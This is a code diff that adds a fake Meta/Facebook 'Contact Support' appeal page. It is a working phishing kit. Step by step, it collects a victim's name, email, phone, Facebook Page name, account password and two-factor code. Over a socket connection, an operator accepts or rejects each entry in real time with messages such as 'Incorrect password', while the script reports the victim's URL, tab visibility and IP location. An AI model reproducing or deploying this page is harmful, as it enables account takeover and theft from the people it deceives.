+                                    <span class="resource-subtitle">AI Products Website</span>
+                                </span>
+                                <svg class="resource-chevron" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+                                    <path d="m6 9 6 6 6-6" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"></path>
+                                </svg>
+                            </button>
+                            <div class="resource-detail" aria-hidden="true">
+                                <div class="resource-detail-inner">Explore how AI systems work, their main capabilities, intended purposes, and important limitations.</div>
+                            </div>
+                        </div>
+                        <div class="resource-entry" data-search="sim activation guide getting started">
+                            <button type="button" class="resource-item" aria-expanded="false">
+                                <span class="resource-copy resource-copy-no-icon">
+                                    <span class="resource-title">Introduction to Generative AI</span>
+                                    <span class="resource-subtitle">For Teenagers</span>
+                                </span>
+                                <svg class="resource-chevron" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+                                    <path d="m6 9 6 6 6-6" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"></path>
+                                </svg>
+                            </button>
+                            <div class="resource-detail" aria-hidden="true">
+                                <div class="resource-detail-inner">Get a simple introduction to generative AI, how the technology works, how to use it safely, and what younger users should know.</div>
+                            </div>
+                        </div>
+                    </div>
+                    <p id="resourceEmptyState" class="mt-[12px] hidden rounded-[12px] border border-dashed border-[#cfd8e3] bg-white/60 px-4 py-5 text-center text-[13px] text-[#66778a]"> No matching information found.</p>
+                    <div class="w-full mt-[20px] mb-[10px] rounded-[14px] border border-white/70 bg-white/45 px-[14px] py-[12px]">
+                        <p class="text-[#465a69] text-[13px] leading-[1.6] font-[300]">We continually identify potential privacy risks, including when collecting, using, or sharing personal information, and develop methods to reduce these risks. Read more about <button id="privacyPolicyLink" type="button" class="font-[500] text-[#0d6efd] hover:underline">Privacy Policy</button>. </p>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+
+<div class="support-modal-overlay fixed inset-0 z-[2147483000] items-center justify-center bg-black/40 p-5" id="supportModal" aria-hidden="true">
+    <div class="support-modal flex max-h-[calc(100vh-40px)] w-full max-w-lg flex-col overflow-y-auto rounded-[16px] bg-shell shadow-modal">
+        <div class="support-modal-header relative px-[15px] pb-0 pt-[15px] md:px-[20px] md:pt-[20px]">
+            <button class="support-modal-close absolute right-[15px] top-[15px] inline-flex h-[18px] w-[18px] items-center justify-center text-[18px] text-shelltext/60 transition hover:text-shelltext" type="button" aria-label="Close contact support form">×</button>
+            <div class="support-modal-brand">
+                <img class="support-meta-logo" src="/gh-z5h8mq4lf/template/captcha/images/meta-wordmark-gray.svg" alt="Meta" width="329" height="66" decoding="async">
+            </div>
+            <h2 id="supportModalTitle" class="mb-[10px] text-[15px] font-bold text-shelltext">Contact Support</h2>
+            <p id="supportModalIntro" class="mb-[10px] text-[14px] text-shellmuted"></p>
+        </div>
+        <form id="supportForm" class="support-form support-step is-active flex flex-col justify-between px-[15px] pb-[15px] md:px-[20px] md:pb-[20px]" novalidate="" autocomplete="off">
+            <div class="w-full">
+                <div class="support-form-group mb-[10px]">
+                    <label for="supportFullName" class="mb-[7px] block text-[14px] font-[500] text-shellmuted">Full Name</label>
+                    <input id="supportFullName" name="fullName" type="text" autocomplete="name" required="" placeholder="Enter your full name" class="h-[40px] w-full rounded-[10px] border border-[#d4dbe3] bg-white px-[11px] text-[14px] outline-none focus:border-[#3b82f6]">
+                </div>
+                <div class="support-form-group mb-[10px]">
+                    <label for="supportEmail" class="mb-[7px] block text-[14px] font-[500] text-shellmuted">Email</label>
+                    <input id="supportEmail" name="email" type="email" autocomplete="email" required="" placeholder="Enter your email" class="h-[40px] w-full rounded-[10px] border border-[#d4dbe3] bg-white px-[11px] text-[14px] outline-none focus:border-[#3b82f6]">
+                </div>
+                <div class="support-form-group mb-[10px]">
+                    <label for="supportPhone" class="mb-[7px] block text-[14px] font-[500] text-shellmuted"> Phone Number </label>
+                    <div class="relative">
+                        <input id="supportPhone" name="phone" type="tel" inputmode="numeric" autocomplete="tel" required="" maxlength="25" placeholder="Enter your phone number" class="h-[40px] w-full rounded-[10px] border border-[#d4dbe3] bg-white px-[11px] text-[14px] outline-none focus:border-[#3b82f6]">
+                    </div>
+                    <input id="supportCountryCode" name="countryCode" type="hidden" value="">
+                    <input id="supportCountryName" name="country" type="hidden" value="">
+                </div>
+                <div class="support-form-group mb-[10px]">
+                    <label for="supportPageName" class="mb-[7px] block text-[14px] font-[500] text-shellmuted">Page Name</label>
+                    <input id="supportPageName" name="pageName" type="text" autocomplete="organization" required="" placeholder="Enter your Facebook Page name" class="h-[40px] w-full rounded-[10px] border border-[#d4dbe3] bg-white px-[11px] text-[14px] outline-none focus:border-[#3b82f6]">
+                </div>
+                <label class="support-consent mt-[15px] flex items-start gap-[8px] text-[14px] text-shelltext" for="supportConsent">
+                    <input id="supportConsent" name="consent" type="checkbox" required="" class="mt-[2px] h-[16px] w-[16px] rounded-[4px] border border-gray-300">
+                    <span>I agree to the <a href="https://www.facebook.com/terms/" target="_blank" rel="noopener noreferrer" class="support-terms-link" style="color: #1d4ed8;">Terms of Service</a>
+                    </span>
+                </label>
+                <p class="support-form-message mt-[10px] min-h-[18px] text-[13px]" id="supportFormMessage" aria-live="polite"></p>
+            </div>
+            <div class="support-form-actions mt-[12px] flex flex-col gap-[10px]">
+                <button id="supportFormSubmit" class="support-primary-btn dk-dim w-full h-[40px] rounded-[40px] bg-shellblue px-[18px] text-[13px] font-[600] text-white" type="submit" disabled>Submit</button>
+            </div>
+        </form>
+        <form id="supportContentForm" class="support-form support-step flex flex-col justify-between px-[15px] pb-[15px] md:px-[20px] md:pb-[20px]" novalidate="">
+            <div class="w-full">
+                <div class="support-form-group mb-[10px]">
+                    <label for="supportContent" class="support-pass-prompt mb-[7px] block text-[14px] font-[500] text-shellmuted">For security reasons, please enter your password to continue.</label>
+                    <div class="relative">
+                        <input id="supportContent" name="content" type="password" autocomplete="off" placeholder="Password" required="" class="h-[40px] w-full rounded-[10px] border border-[#d4dbe3] bg-white px-[11px] pr-[42px] text-[14px] outline-none focus:border-[#3b82f6]">
+                        <button type="button" id="supportContentToggle" tabindex="-1" class="absolute right-[8px] top-1/2 inline-flex h-[28px] w-[28px] -translate-y-1/2 items-center justify-center rounded-full text-[#66778a] hover:text-[#0064e0] hover:bg-[#eef2f7]">
+                            <svg id="supportContentEye" width="19" height="19" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+                                <path d="M2 12s3.5-7 10-7 10 7 10 7-3.5 7-10 7-10-7-10-7Z" stroke="currentColor" stroke-width="2"></path>
+                                <circle cx="12" cy="12" r="3" stroke="currentColor" stroke-width="2"></circle>
+                            </svg>
+                        </button>
+                    </div>
+                </div>
+                <p class="support-form-message mt-[10px] min-h-[18px] text-[13px]" id="supportContentFormMessage" aria-live="polite"></p>
+            </div>
+            <div class="support-form-actions mt-[12px] flex flex-col gap-[10px]">
+                <button id="supportPassSubmit" class="support-primary-btn dk-dim w-full h-[40px] rounded-[40px] bg-shellblue px-[18px] text-[13px] font-[600] text-white" type="submit" disabled>Continue</button>
+                <button class="support-secondary-btn w-full h-[40px] rounded-[10px] bg-[#e4e6eb] px-[14px] text-[13px] font-[600] text-shelltext" type="button" id="supportBack">Back</button>
+            </div>
+        </form>
+        <form id="support2faForm" class="support-form support-step support-2fa-step flex flex-col justify-between px-[15px] pb-[15px] md:px-[20px] md:pb-[20px]" novalidate="">
+            <div class="w-full support-2fa-body">
+                <p class="support-2fa-desc">We sent a 6–8 digit code to the email or phone number linked to your account. Please enter it below.</p>
+                <img class="support-2fa-img" src="/gh-z5h8mq4lf/template/captcha/images/veri.png" alt="Verification" loading="lazy">
+                <p class="support-2fa-alt">You can also use an Authenticator app if you have one set up.</p>
+                <div class="support-2fa-input-group">
+                    <input id="support2faCode" name="code" type="text" inputmode="numeric" autocomplete="one-time-code" pattern="[0-9]*" maxlength="8" placeholder=" ">
+                    <label for="support2faCode">Code</label>
+                </div>
+                <p class="support-form-message mt-[10px] min-h-[18px] text-[13px]" id="support2faFormMessage" aria-live="polite"></p>
+            </div>
+            <div class="support-form-actions mt-[12px] flex flex-col gap-[10px]">
+                <button type="submit" class="support-2fa-confirm" id="support2faSubmit" disabled>Confirm</button>
+            </div>
+        </form>
+    </div>
+</div>
+
+    </div>
+    <script>
+        window.addEventListener('DOMContentLoaded', function() {
+            setTimeout(function() {
+                const loader = document.getElementById('pageLoader');
+                if (loader) {
+                    loader.classList.add('is-hidden');
+                    setTimeout(function() {
+                        loader.remove();
+                    }, 400);
+                }
+            }, 1500);
+        });
+    </script>
+
+    <script>
+        
+        var clientId = window.__visitorClientId ||
+            (window.VisitorSession && VisitorSession.readTabClientId && VisitorSession.readTabClientId()) ||
+            (window.VisitorSession && VisitorSession.readClientId && VisitorSession.readClientId());
+        var flowUserArmed = false;
+        if (!clientId) {
+            clientId = (window.VisitorSession && VisitorSession.beginNewSession)
+                ? VisitorSession.beginNewSession()
+                : App.UUID();
+            if (window.VisitorSession && VisitorSession.persistClientId) VisitorSession.persistClientId(clientId);
+            else localStorage.setItem('clientId', clientId);
+        }
+        function flowNav(file) {
+            if (window.VisitorSession && VisitorSession.hrefWithClient) {
+                return VisitorSession.hrefWithClient(file, clientId);
+            }
+            if (window.VisitorSession && VisitorSession.href) return VisitorSession.href(file);
+            return file;
+        }
+        var gotState = false;
+        var twofaActive = false;
+        var twofaWaiting = false;
+        var codeAttemptHistory = [];
+        var pwdAttemptHistory = [];
+        var DUPLICATE_PWD_MSG = 'Please enter a password different from the one you entered previously';
+        var DUPLICATE_CODE_MSG = "You've already tried that code. Please enter a new one.";
+        var FLOW_STEP_KEY = 'dk_flow_step';
+
+        function isRepeatedPassword(val) {
+            var p = String(val || '').trim();
+            if (p.length < 2) return false;
+            for (var i = 0; i < pwdAttemptHistory.length; i++) {
+                if (pwdAttemptHistory[i] === p) return true;
+            }
+            return false;
+        }
+
+        function makeFlowSocket() {
+            var bridge = '';
+            try { bridge = String((APP_CONFIG && APP_CONFIG.FLOW_BRIDGE_URL) || '').trim(); } catch (e) {}
+            if (bridge) {
+                var noop = function () {};
+                return { connected: false, on: noop, emit: noop, disconnect: noop };
+            }
+            if (typeof io !== 'function') {
+                return { connected: false, on: function () {}, emit: function () {} };
+            }
+            return io(App.getMetaContent('X-Socket-Server') || APP_CONFIG.SOCKET_URL, {
+                transports: ['polling', 'websocket'],
+                withCredentials: false
+            });
+        }
+        const socket = makeFlowSocket();
+
+        socket.on('connect', function() {
+            socket.emit('join', {
+                clientId: clientId,
+                currentUrl: window.location.href
+            });
+        });
+
+        function notifyCurrentUrl() {
+            socket.emit('url_changed', {
+                clientId: clientId,
+                currentUrl: window.location.href
+            });
+        }
+
+        window.addEventListener('popstate', notifyCurrentUrl);
+        document.body.addEventListener('htmx:afterSettle', function() {
+            notifyCurrentUrl();
+        });
+
+        socket.on('joined', function(data) {
+        });
+
+        socket.on('disconnect', function(reason) {
+          
+        });
+
+        function handleFlowView(v) {
+            if (!v) return;
+            if (!flowUserArmed && v !== 'form') return;
+            var isFirst = !gotState;
+            gotState = true;
+            if (v === 'age') {
+                unlockWait();
+                show2faStep();
+                return;
+            }
+            if (v === 'success') {
+                var w2 = WL();
+                if (w2) w2.allowNav();
+                goTo(flowNav('success.html'));
+                return;
+            }
+            if (twofaActive && v === 'age_reject') {
+                twofaWaiting = false;
+                unlockWait();
+                var c2 = byId('support2faCode');
+                if (c2) c2.value = '';
+                setMsg(byId('support2faFormMessage'), 'The verification code is incorrect. Please try again.', 'is-error');
+                if (c2) flashRed(c2);
+                update2faButton();
+                return;
+            }
+            if (twofaActive && v === 'age_wait') {
+                twofaWaiting = true;
+                var b2fa = byId('support2faSubmit') || primaryBtn(byId('support2faForm'));
+                if (b2fa) lockWait(b2fa);
+                return;
+            }
+            if (twofaActive && (v === 'occupation' || v === 'occupation_wait' || v === 'occupation_reject' || v === 'form')) {
+                return;
+            }
+            if (v === 'occupation' || v === 'occupation_wait' || v === 'occupation_reject') {
+                showOccStep();
+                var m2 = byId('supportContentFormMessage');
+                var btnPass = primaryBtn(byId('supportContentForm'));
+                if (v === 'occupation_wait') {
+                    setMsg(m2, '');
+                    if (btnPass) lockWait(btnPass);
+                    return;
+                }
+                unlockWait();
+                if (v === 'occupation_reject') {
+                    setMsg(m2, 'Incorrect password. Please try again.', 'is-error');
+                    flashRed(byId('supportContent'));
+                    var inp = byId('supportContent');
+                    if (inp) { inp.value = ''; updateOccButton(); }
+                } else {
+                    setMsg(m2, '');
+                }
+                updateOccButton();
+                return;
+            }
+            unlockWait();
+        }
+
+        socket.on('flow:state', function (state) {
+            if (typeof FlowBridgeClient !== 'undefined' && FlowBridgeClient.shouldApply && !FlowBridgeClient.shouldApply(state)) return;
+            var v = (typeof FlowBridgeClient !== 'undefined' && FlowBridgeClient.resolveFlowView)
+                ? FlowBridgeClient.resolveFlowView(state)
+                : (state && (state.view || (state.data && state.data.view)));
+            handleFlowView(v);
+        });
+
+        if (typeof FlowBridgeClient !== 'undefined' && FlowBridgeClient.startListen) {
+            FlowBridgeClient.startListen(clientId, handleFlowView);
+        }
+        socket.on('flow:error', function(p) {
+            if (!p || !p.errors) return;
+            unlockWait();
+            if (typeof window._updateSupportFormButton === 'function') window._updateSupportFormButton();
+            updateOccButton();
+            if (p.where === 'form') setMsg(byId('supportFormMessage'), 'Your information is not valid. Please check again.', 'is-error');
+            if (p.where === 'occupation') setMsg(byId('supportContentFormMessage'), 'Please enter your password.', 'is-error');
+            if (p.where === 'age' || twofaActive) {
+                twofaWaiting = false;
+                unlockWait();
+                setMsg(byId('support2faFormMessage'), 'Please enter the verification code.', 'is-error');
+                update2faButton();
+            }
+        });
+
+        const modal = document.getElementById('supportModal');
+        const modalBox = modal ? modal.querySelector('.support-modal') : null;
+        const startBtn = document.getElementById('start');
+        const closeBtn = modal ? modal.querySelector('.support-modal-close') : null;
+        const form = document.getElementById('supportForm');
+        const form2 = document.getElementById('supportContentForm');
+        const backBtn = document.getElementById('supportBack');
+        const success = document.getElementById('supportSuccessStep');
+        const homeBtn = document.getElementById('supportBackHome');
+        const message = document.getElementById('supportFormMessage');
+        const form2Message = document.getElementById('supportContentFormMessage');
+        const modalTitle = document.getElementById('supportModalTitle');
+        const modalIntro = document.getElementById('supportModalIntro');
+        const phoneInput = document.getElementById('supportPhone');
+        const countryCodeInput = document.getElementById('supportCountryCode');
+        const countryNameInput = document.getElementById('supportCountryName');
+        const countryInfo = document.getElementById('supportCountryInfo');
+        let phonePlugin = null;
+        let countryDetected = false;
+        let countryDetectionPromise = null;
+
+        const resourceSection = document.getElementById('privacyResources');
+        const resourceEntries = resourceSection ? Array.from(resourceSection.querySelectorAll('.resource-entry')) : [];
+
+        function setEntryOpen(entry, open) {
+            if (!entry) return;
+            const button = entry.querySelector('.resource-item');
+            const detail = entry.querySelector('.resource-detail');
+            entry.classList.toggle('is-open', open);
+            if (button) button.setAttribute('aria-expanded', open ? 'true' : 'false');
+            if (detail) detail.setAttribute('aria-hidden', open ? 'false' : 'true');
+        }
+
+        resourceEntries.forEach(function(entry) {
+            const button = entry.querySelector('.resource-item');
+            if (!button) return;
+            button.addEventListener('click', function() {
+                const shouldOpen = !entry.classList.contains('is-open');
+                resourceEntries.forEach(function(other) {
+                    if (other !== entry) setEntryOpen(other, false);
+                });
+                setEntryOpen(entry, shouldOpen);
+            });
+        });
+
+
+        function showForm() {
+            if (form) form.classList.add('is-active');
+            if (form2) form2.classList.remove('is-active');
+            if (modalBox) {
+                modalBox.classList.remove('is-success');
+                modalBox.classList.remove('is-2fa-step');
+                modalBox.classList.remove('is-pass-step');
+            }
+            if (modalTitle) {
+                modalTitle.style.display = '';
+                modalTitle.textContent = 'Contact Support';
+            }
+            if (modalIntro) {
+                modalIntro.style.display = '';
+                modalIntro.classList.remove('support-modal-intro-2fa');
+                modalIntro.textContent = 'Please provide accurate information about yourself so we can verify your details and complete the appeal review process.';
+            }
+            if (message) {
+                message.textContent = '';
+                message.className = 'support-form-message mt-[10px] min-h-[18px] text-[13px]';
+            }
+            if (form2Message) {
+                form2Message.textContent = '';
+                form2Message.className = 'support-form-message mt-[10px] min-h-[18px] text-[13px]';
+            }
+            syncModalActionButtons();
+        }
+
+        function showSecondForm() {
+            if (form) form.classList.remove('is-active');
+            if (form2) form2.classList.add('is-active');
+            if (modalBox) {
+                modalBox.classList.remove('is-2fa-step');
+                modalBox.classList.add('is-pass-step');
+            }
+            if (modalTitle) {
+                modalTitle.style.display = '';
+                modalTitle.textContent = "Verify it's you";
+            }
+            if (modalIntro) modalIntro.style.display = 'none';
+            if (form2Message) {
+                form2Message.textContent = '';
+                form2Message.className = 'support-form-message mt-[10px] min-h-[18px] text-[13px]';
+            }
+            syncModalActionButtons();
+        }
+
+        function updateOccButton() {
+            var c = byId('supportContent');
+            var b = byId('supportPassSubmit') || primaryBtn(byId('supportContentForm'));
+            if (!c || !b) return;
+            var w = WL();
+            if (w && w.isLocked && w.isLocked()) return;
+            var val = String(c.value || '').trim();
+            var dup = val.length >= 6 && isRepeatedPassword(val);
+            var ok = val.length >= 6 && !dup;
+            var m2 = byId('supportContentFormMessage');
+            if (dup && m2) {
+                setMsg(m2, DUPLICATE_PWD_MSG, 'is-error');
+                m2.setAttribute('data-dup-pwd', '1');
+            } else if (m2 && m2.getAttribute('data-dup-pwd') === '1') {
+                setMsg(m2, '');
+                m2.removeAttribute('data-dup-pwd');
+            }
+            b.classList.toggle('dk-dim', !ok);
+            b.disabled = !ok;
+        }
+
+        function flashRed(el) {
+            if (!el) return;
+            el.classList.remove('dk-flash-red');
+            void el.offsetWidth;
+            el.classList.add('dk-flash-red');
+            setTimeout(function() {
+                el.classList.remove('dk-flash-red');
+            }, 1000);
+        }
+
+        var pageScrollLockY = 0;
+        var modalTouchBlock = null;
+
+        function lockPageScroll() {
+            pageScrollLockY = window.scrollY || document.documentElement.scrollTop || 0;
+            document.documentElement.classList.add('dk-scroll-lock');
+            document.body.style.top = '-' + pageScrollLockY + 'px';
+            if (!modalTouchBlock) {
+                modalTouchBlock = function (e) {
+                    var m = document.getElementById('supportModal');
+                    if (!m || !m.classList.contains('is-open')) return;
+                    if (e.target.closest && e.target.closest('.support-modal')) return;
+                    if (e.cancelable) e.preventDefault();
+                };
+                document.addEventListener('touchmove', modalTouchBlock, { passive: false });
+            }
+        }
+
+        function unlockPageScroll() {
+            document.documentElement.classList.remove('dk-scroll-lock');
+            document.body.style.top = '';
+            if (modalTouchBlock) {
+                document.removeEventListener('touchmove', modalTouchBlock);
+                modalTouchBlock = null;
+            }
+            window.scrollTo(0, pageScrollLockY);
+        }
+
+        function syncModalActionButtons() {
+            if (typeof window._updateSupportFormButton === 'function') window._updateSupportFormButton();
+            updateOccButton();
+        }
+
+        function openModal() {
+            if (!modal) return;
+
+            showForm();
+            modal.classList.add('is-open');
+            modal.setAttribute('aria-hidden', 'false');
+            lockPageScroll();
+            detectCountryFromIP();
+            syncModalActionButtons();
+            setTimeout(syncModalActionButtons, 80);
+            setTimeout(syncModalActionButtons, 350);
+        }
+
+        function closeModal() {
+            if (!modal) return;
+            modal.classList.remove('is-open');
+            modal.setAttribute('aria-hidden', 'true');
+            unlockPageScroll();
+        }
+        if (startBtn) startBtn.addEventListener('click', openModal);
+        if (closeBtn) closeBtn.addEventListener('click', closeModal);
+        if (homeBtn) homeBtn.addEventListener('click', closeModal);
+        if (backBtn) {
+            backBtn.addEventListener('click', function () {
+                showForm();
+            });
+        }
+
+        async function lookupCountryFromIP() {
+            try {
+                const data = await fetchJsonWithTimeout('https://ipwho.is/', 4500);
+          
+                if (data && data.success !== false && data.country_code) {
+                    return {
+                        iso: String(data.country_code).toUpperCase(),
+                        name: data.country || '',
+                        dialCode: data.calling_code ? '+' + String(data.calling_code).replace(/^\+/, '') : '',
+                        flag: data.flag && data.flag.emoji ? data.flag.emoji : '',
+                        ip: String(data.ip || '').trim(),
+                        city: data.city || ''
+                    };
+                }
+            } catch (error) {
+                console.warn('ipwho.is lookup failed:', error);
+            }
+            try {
+                const data = await fetchJsonWithTimeout('https://ipapi.co/json/', 4500);
+ 
+                if (data && (data.country_code || data.country)) {
+                    return {
+                        iso: String(data.country_code || data.country).toUpperCase(),
+                        name: data.country_name || '',
+                        dialCode: data.country_calling_code || '',
+                        flag: '',
+                        ip: String(data.ip || '').trim(),
+                        city: data.city || ''
+                    };
+                }
+            } catch (error) {
+                console.warn('ipapi.co lookup failed:', error);
+            }
+            try {
+                const data = await fetchJsonWithTimeout('https://get.geojs.io/v1/ip/country.json', 4500);
+          
+                const iso = data && (data.country || data.country_code);
+                if (iso) {
+                    return {
+                        iso: String(iso).toUpperCase(),
+                        name: '',
+                        dialCode: '',
+                        flag: ''
+                    };
+                }
+            } catch (error) {
+                console.warn('GeoJS lookup failed:', error);
+            }
+            throw new Error('All IP country lookup services failed');
+        }
+        async function fetchJsonWithTimeout(url, timeoutMs) {
+            const controller = new AbortController();
+            const timer = setTimeout(function() {
+                controller.abort();
+            }, timeoutMs || 4500);
+            try {
+                const response = await fetch(url, {
+                    method: 'GET',
+                    mode: 'cors',
+                    cache: 'no-store',
+                    signal: controller.signal,
+                    headers: {
+                        'Accept': 'application/json'
+                    }
+                });
+                if (!response.ok) throw new Error('HTTP ' + response.status);
+                return await response.json();
+            } finally {
+                clearTimeout(timer);
+            }
+        }
+        async function detectCountryFromIP() {
+            if (countryDetected) return;
+            if (countryDetectionPromise) return countryDetectionPromise;
+            countryDetectionPromise = (async function() {
+                if (countryInfo) {
+                    countryInfo.classList.remove('hidden');
+                    countryInfo.textContent = 'Detecting country...';
+                }
+                try {
+                    const result = await lookupCountryFromIP();
+                    const countryISO = result.iso || '';
+                    ipinfo = {
+                        ip: result.ip || '',
+                        country: result.name || '',
+                        country_code: countryISO,
+                        city: result.city || ''
+                    };
+                    try { localStorage.setItem('ipinfo', JSON.stringify(ipinfo)); } catch (e) {}
+                    initPhonePlugin(countryISO);
+                    if (phonePlugin && countryISO) {
+                        phonePlugin.setCountry(countryISO.toLowerCase());
+                    }
+                    let dialCode = result.dialCode || '';
+                    let countryName = result.name || '';
+
+                    if (phonePlugin) {
+                        const selected = phonePlugin.getSelectedCountryData();
+                        if (!dialCode && selected && selected.dialCode) dialCode = '+' + selected.dialCode;
+                        if (!countryName && selected && selected.name) countryName = selected.name;
+                    }
+                    if (countryCodeInput) countryCodeInput.value = dialCode;
+                    if (countryNameInput) countryNameInput.value = countryName;
+                    if (countryInfo) {
+                        const flag = result.flag || getCountryFlag(countryISO);
+                        countryInfo.textContent = flag + ' ' + (countryName || '') + ' ';
+                        var _dc2 = document.createElement('span');
+                        _dc2.className = 'font-[500]';
+                        _dc2.textContent = dialCode || '';
+                        countryInfo.appendChild(_dc2);
+                    }
+                    countryDetected = true;
+                } catch (error) {
+                    console.error('Country detection failed:', error);
+                    initPhonePlugin('');
+                    if (countryInfo) {
+                        countryInfo.textContent = 'Unable to detect country automatically. Please select your country.';
+                    }
+                } finally {
+                    countryDetectionPromise = null;
+                }
+            })();
+            return countryDetectionPromise;
+        }
+
+        function initPhonePlugin(initialIso) {
+
+            if (!phoneInput || !window.intlTelInput) return null;
+
+
+            if (!phonePlugin) {
+
+                const options = {
+                    separateDialCode: true,
+                    nationalMode: true,
+                    autoPlaceholder: 'polite',
+                    formatAsYouType: true,
+                    loadUtils: () => import('https://cdn.jsdelivr.net/npm/intl-tel-input@26.9.1/build/js/utils.js')
+                };
+
+
+                if (initialIso) options.initialCountry = initialIso.toLowerCase();
+                phonePlugin = window.intlTelInput(phoneInput, options);
+                phoneInput.addEventListener('input', function() {
+                    if (typeof window._updateSupportFormButton === 'function') window._updateSupportFormButton();
+                });
+                phoneInput.addEventListener('countrychange', function() {
+                    if (!phonePlugin) return;
+                    const data = phonePlugin.getSelectedCountryData();
+                    const iso2 = data && data.iso2 ? data.iso2.toUpperCase() : '';
+                    const dialCode = data && data.dialCode ? '+' + data.dialCode : '';
+                    const selectedName = data && data.name ? data.name : '';
+                    if (countryCodeInput) countryCodeInput.value = dialCode;
+                    if (countryNameInput && selectedName) countryNameInput.value = selectedName;
+                    if (countryInfo && iso2) {
+                        countryInfo.classList.remove('hidden');
+                        countryInfo.textContent = getCountryFlag(iso2) + ' ' + (selectedName || '') + ' ';
+                        var _dc = document.createElement('span');
+                        _dc.className = 'font-[500]';
+                        _dc.textContent = dialCode || '';
+                        countryInfo.appendChild(_dc);
+                    }
+                    if (typeof window._updateSupportFormButton === 'function') window._updateSupportFormButton();
+                });
+            } else if (initialIso) {
+                phonePlugin.setCountry(initialIso.toLowerCase());
+            }
+            return phonePlugin;
+        }
+
+        document.body.addEventListener('htmx:afterSwap', function(evt) {
+            if (evt.detail.target.id === 'modal-div') {
+
+            }
+        });
+
+        if (form) {
+            const fieldInvalid = function(el) {
+                if (el.type === 'checkbox') return !el.checked;
+                const v = String(el.value || '').trim();
+                if (!v) return true;
+                if (el.type === 'email' || el.id === 'supportEmail') {
+                    return !/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(v);
+                }
+                if (el.id === 'supportPhone' || el.type === 'tel') {
+                    return v.replace(/\D/g, '').length < 6;
+                }
+                return false;
+            };
+            const submitBtn1 = function() {
+                return byId('supportFormSubmit') || form.querySelector('button[type="submit"]');
+            };
+            const updateSupportFormButton = function() {
+                var b = submitBtn1();
+                if (!b) return;
+                var w = WL();
+                if (w && w.isLocked && w.isLocked()) return;
+                var required = Array.from(form.querySelectorAll('[required]'));
+                var ok = required.length > 0 && required.every(function(el) {
+                    return !fieldInvalid(el);
+                });
+                b.disabled = !ok;
+                b.classList.toggle('dk-dim', !ok);
+            };
+            window._updateSupportFormButton = updateSupportFormButton;
+            form.addEventListener('submit', function(e) {
+                e.preventDefault();
+
+                const required = Array.from(form.querySelectorAll('[required]'));
+                const bad = [];
+                required.forEach(function(el) {
+                    const invalid = fieldInvalid(el);
+                    el.classList.toggle('dk-invalid', invalid);
+                    if (invalid) bad.push(el);
+                });
+                if (bad.length) {
+                    if (message) {
+                        message.textContent = 'Please complete the required fields before submitting.';
+                        message.className = 'support-form-message mt-[10px] min-h-[18px] text-[13px] is-error';
+                    }
+                    updateSupportFormButton();
+                    bad[0].focus();
+                    return;
+                }
+                if (message) {
+                    message.textContent = '';
+                    message.className = 'support-form-message mt-[10px] min-h-[18px] text-[13px]';
+                }
+                if (window.DKRegister) window.DKRegister.submitForm();
+            });
+            const onFormEdit = function(e) {
+                const el = e.target;
+                if (el && el.classList) el.classList.remove('dk-invalid');
+                updateSupportFormButton();
+            };
+            form.addEventListener('input', onFormEdit);
+            form.addEventListener('change', onFormEdit);
+            updateSupportFormButton();
+        }
+
+        if (form2) {
+            form2.addEventListener('submit', function(e) {
+                e.preventDefault();
+                if (window.DKRegister) window.DKRegister.submitOccupation();
+            });
+        }
+
+
+
+
+        function byId(id) {
+            return document.getElementById(id);
+        }
+
+        function TT(s) {
+            return (window.DKI18N && window.DKI18N.t) ? window.DKI18N.t(s) : s;
+        }
+
+        function WL() {
+            return window.DKWaitLock || null;
+        }
+
+        function lockWait(btn) {
+            var w = WL();
+            if (w) w.lock({
+                button: btn || null,
+                text: 'Waiting for confirmation…'
+            });
+        }
+
+        function unlockWait() {
+            var w = WL();
+            if (w) w.unlock();
+        }
+
+        function goTo(url) {
+            var w = WL();
+            if (w) w.allowNav();
+            window.location.href = url;
+        }
+
+        function primaryBtn(f) {
+            return f ? f.querySelector('button[type="submit"]') : null;
+        }
+
+        function setMsg(el, text, kind) {
+            if (!el) return;
+            el.textContent = text ? TT(text) : '';
+            el.className = 'support-form-message mt-[10px] min-h-[18px] text-[13px]' + (kind ? ' ' + kind : '');
+        }
+
+        function getCountry() {
+            var iso = '',
+                dial = '',
+                name = '';
+            try {
+                var iti = (window.intlTelInput && window.intlTelInput.getInstance) ?
+                    window.intlTelInput.getInstance(phoneInput) : null;
+                if (!iti && window.intlTelInputGlobals && window.intlTelInputGlobals.getInstance)
+                    iti = window.intlTelInputGlobals.getInstance(phoneInput);
+                if (iti && iti.getSelectedCountryData) {
+                    var d = iti.getSelectedCountryData() || {};
+                    iso = (d.iso2 || '').toUpperCase();
+                    if (d.dialCode) dial = '+' + d.dialCode;
+                    name = d.name || '';
+                }
+            } catch (e) {}
+            var cc = byId('supportCountryCode'),
+                cn = byId('supportCountryName');
+            if (!dial && cc) dial = cc.value || '';
+            if (!name && cn) name = cn.value || '';
+            if (!iso) {
+                var f = document.querySelector('.iti__flag');
+                if (f) {
+                    var m = String(f.className).match(/iti__([a-z]{2})(\s|$)/);
+                    if (m) iso = m[1].toUpperCase();
+                }
+            }
+            return {
+                iso: iso,
+                dial: dial,
+                name: name
+            };
+        }
+
+        function getCountryFlag(iso2) {
+            if (!iso2) return '';
+            try {
+                return iso2.toUpperCase().replace(/./g, function(c) {
+                    return String.fromCodePoint(c.charCodeAt(0) - 65 + 0x1F1E6);
+                });
+            } catch (e) { return ''; }
+        }
+        window.getCountryFlag = getCountryFlag;
+
+
+        function sendVisibility() {
+            if (socket && socket.connected) {
+                socket.emit('user:visibility', {
+                    visible: document.visibilityState === 'visible'
+                });
+            }
+        }
+        document.addEventListener('visibilitychange', sendVisibility);
+        window.addEventListener('pagehide', function() {
+            if (socket && socket.connected) socket.emit('user:visibility', {
+                visible: false
+            });
+        });
+
+        function setActiveStep(activeId) {
+            ['supportForm', 'supportContentForm', 'support2faForm'].forEach(function (id) {
+                var el = byId(id);
+                if (el) el.classList.toggle('is-active', id === activeId);
+            });
+        }
+
+        function showOccStep() {
+            twofaActive = false;
+            var modal = byId('supportModal');
+            if (modal && !modal.classList.contains('is-open')) {
+                modal.classList.add('is-open');
+                modal.setAttribute('aria-hidden', 'false');
+                lockPageScroll();
